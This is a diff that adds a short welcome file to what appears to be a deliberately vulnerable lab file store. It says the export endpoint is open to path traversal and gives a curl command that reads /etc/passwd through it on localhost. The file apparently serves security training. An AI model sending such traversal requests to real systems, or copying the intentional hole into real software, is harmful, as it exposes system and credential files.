@@ -1,0 +1,6 @@
+Welcome to the lab file store.
+
+This directory is readable through /api/export?file=<name> and is
+vulnerable to path traversal (../../...). Try:
+
+  curl 'http://localhost:8080/api/export?file=../../etc/passwd'
